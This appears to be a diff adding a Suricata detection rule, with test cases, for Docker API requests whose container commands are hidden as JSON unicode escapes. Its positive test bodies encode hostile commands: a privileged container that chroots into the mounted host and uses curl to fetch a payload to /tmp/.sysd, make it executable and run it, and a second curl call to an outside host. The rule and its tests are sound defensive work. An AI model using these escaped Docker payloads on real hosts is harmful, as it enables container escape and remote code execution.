@@ -1,0 +1,90 @@
+name: "MALWARE Docker API Container Body with JSON Unicode-Escaped ASCII Command Text"
+
+rule: >-
+  alert http any any -> $HOME_NET any (msg:"CYFAR MALWARE Docker API container create or exec body with JSON unicode-escaped ASCII command text"; flow:to_server,established; http.method; content:"POST"; http.uri; pcre:"/\/(?:v[0-9.]+(?:\/|%2f))?containers(?:\/|%2f)(?:create|[^\/?]+(?:\/|%2f)exec)(?:\?|$)/i"; http.request_body; content:"|5c|u00"; fast_pattern; pcre:"/(?:\\u00[2-7][0-9a-f]){8}/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/highway-to-vshell-cpanel-cron-jobs-a-docker-upload-and-snowlight.md; classtype:trojan-activity; sid:1000898007; rev:1; metadata:created_at 2026_12_12, updated_at 2026_12_12, deployment Internal;)
+
+tests:
+  - name: "positive-container-create-fully-unicode-escaped-cmd"
+    expected_sids: [1000898007]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2375
+      method: POST
+      uri: "/v1.43/containers/create?name=zz_p11"
+      host: "198.51.100.20:2375"
+      headers:
+        User-Agent: "python-requests/2.33.0"
+        Accept-Encoding: "gzip, deflate"
+        Accept: "*/*"
+        Connection: "keep-alive"
+        Content-Type: "application/json"
+      body: "{\"Image\": \"alpine:3.19\", \"Cmd\": [\"\\u0073\\u0068\", \"\\u002d\\u0063\", \"\\u0063\\u0068\\u0072\\u006f\\u006f\\u0074\\u0020\\u002f\\u0068\\u006f\\u0073\\u0074\\u0020\\u002f\\u0062\\u0069\\u006e\\u002f\\u0073\\u0068\\u0020\\u002d\\u0063\\u0020\\u0027\\u0063\\u0075\\u0072\\u006c\\u0020\\u002d\\u0073\\u0020\\u002d\\u002d\\u006d\\u0061\\u0078\\u002d\\u0074\\u0069\\u006d\\u0065\\u0020\\u0034\\u0030\\u0020\\u002d\\u0048\\u0020\\u0027\\u005c\\u0027\\u0027\\u0054\\u006f\\u006b\\u0065\\u006e\\u003a\\u0020\\u0036\\u0062\\u0031\\u0066\\u0030\\u0063\\u0039\\u0065\\u0032\\u0064\\u0034\\u0061\\u0034\\u0037\\u0062\\u0033\\u0061\\u0038\\u0065\\u0035\\u0066\\u0031\\u0063\\u0032\\u0037\\u0064\\u0039\\u0030\\u0065\\u0033\\u0062\\u0034\\u0027\\u005c\\u0027\\u0027\\u0020\\u0027\\u005c\\u0027\\u0027\\u0068\\u0074\\u0074\\u0070\\u003a\\u002f\\u002f\\u0039\\u0032\\u002e\\u0031\\u0031\\u0039\\u002e\\u0031\\u0037\\u0038\\u002e\\u0035\\u0039\\u003a\\u0031\\u0038\\u0030\\u0038\\u0033\\u002f\\u0061\\u0070\\u0069\\u002f\\u0064\\u006f\\u0077\\u006e\\u006c\\u006f\\u0061\\u0064\\u002f\\u0073\\u0074\\u0061\\u0067\\u0065\\u006c\\u0065\\u0073\\u0073\\u003f\\u0061\\u0072\\u0063\\u0068\\u003d\\u006c\\u0069\\u006e\\u0075\\u0078\\u005f\\u0061\\u006d\\u0064\\u0036\\u0034\\u0026\\u0069\\u0064\\u003d\\u0031\\u0026\\u0075\\u0070\\u0078\\u003d\\u0066\\u0061\\u006c\\u0073\\u0065\\u0027\\u005c\\u0027\\u0027\\u0020\\u002d\\u006f\\u0020\\u002f\\u0074\\u006d\\u0070\\u002f\\u002e\\u0073\\u0079\\u0073\\u0064\\u003b\\u0020\\u0063\\u0068\\u006d\\u006f\\u0064\\u0020\\u0037\\u0035\\u0035\\u0020\\u002f\\u0074\\u006d\\u0070\\u002f\\u002e\\u0073\\u0079\\u0073\\u0064\\u003b\\u0020\\u002f\\u0074\\u006d\\u0070\\u002f\\u002e\\u0073\\u0079\\u0073\\u0064\\u0027\"], \"Tty\": false, \"HostConfig\": {\"Binds\": [\"\\u002f\\u003a\\u002f\\u0068\\u006f\\u0073\\u0074\"], \"Privileged\": true, \"NetworkMode\": \"host\"}}"
+
+  - name: "positive-exec-by-name-unicode-escaped-cmd"
+    expected_sids: [1000898007]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2375
+      method: POST
+      uri: "/v1.43/containers/zz_p11/exec"
+      host: "10.0.0.25:2375"
+      headers:
+        Content-Type: "application/json"
+      body: "{\"AttachStdout\": true, \"Cmd\": [\"\\u0073\\u0068\", \"\\u002d\\u0063\", \"\\u0063\\u0075\\u0072\\u006c\\u0020\\u002d\\u0073\\u0020\\u0068\\u0074\\u0074\\u0070\\u003a\\u002f\\u002f\\u0032\\u0030\\u0033\\u002e\\u0030\\u002e\\u0031\\u0031\\u0033\\u002e\\u0039\\u002f\\u0078\"]}"
+
+  - name: "negative-go-json-escapes-for-ampersand-and-angle-brackets"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2375
+      method: POST
+      uri: "/v1.43/containers/create?name=build1"
+      host: "10.20.0.5:2375"
+      headers:
+        User-Agent: "Docker-Client/24.0.7 (linux)"
+        Content-Type: "application/json"
+      body: "{\"Image\":\"alpine:3.19\",\"Cmd\":[\"sh\",\"-c\",\"apk add curl \\u0026\\u0026 make test \\u003e/tmp/out.log 2\\u003e\\u00261 \\u0026\\u0026 echo done\"],\"HostConfig\":{\"Binds\":[\"/srv/ws:/ws\"]}}"
+
+  - name: "negative-ci-container-create-with-curl-healthcheck"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2375
+      method: POST
+      uri: "/v1.43/containers/create?name=ci-job-4812"
+      host: "10.20.0.5:2375"
+      headers:
+        User-Agent: "docker-py/7.1.0 python-requests/2.33.0"
+        Content-Type: "application/json"
+      body: "{\"Image\": \"alpine:3.19\", \"Cmd\": [\"sh\", \"-c\", \"apk add --no-cache curl && curl -s --max-time 40 -o /tmp/health.json http://app.internal:8080/api/health\"], \"HostConfig\": {\"Binds\": [\"/srv/ci/workspace:/workspace:ro\"]}}"
+
+  - name: "negative-node-debug-container-chroot-host"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2375
+      method: POST
+      uri: "/v1.43/containers/create?name=node-debugger-k8s-w2"
+      host: "10.20.0.5:2375"
+      headers:
+        User-Agent: "Docker-Client/24.0.7 (linux)"
+        Content-Type: "application/json"
+      body: "{\"Image\": \"busybox:1.36\", \"Cmd\": [\"chroot\", \"/host\", \"/bin/sh\", \"-c\", \"systemctl status kubelet --no-pager; journalctl -u kubelet -n 50 --no-pager\"], \"Tty\": true, \"HostConfig\": {\"Binds\": [\"/:/host\"], \"Privileged\": true, \"PidMode\": \"host\", \"NetworkMode\": \"host\"}}"
+
+  - name: "negative-python-json-dumps-non-ascii-label"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2375
+      method: POST
+      uri: "/v1.43/containers/create?name=app"
+      host: "10.0.0.25:2375"
+      headers:
+        Content-Type: "application/json"
+      body: "{\"Image\": \"alpine:3.19\", \"Cmd\": [\"sh\", \"-c\", \"echo ready\"], \"Labels\": {\"team\": \"\\u5e94\\u7528\\u5f00\\u53d1\\u56e2\\u961f\\u6807\\u7b7e\"}}"
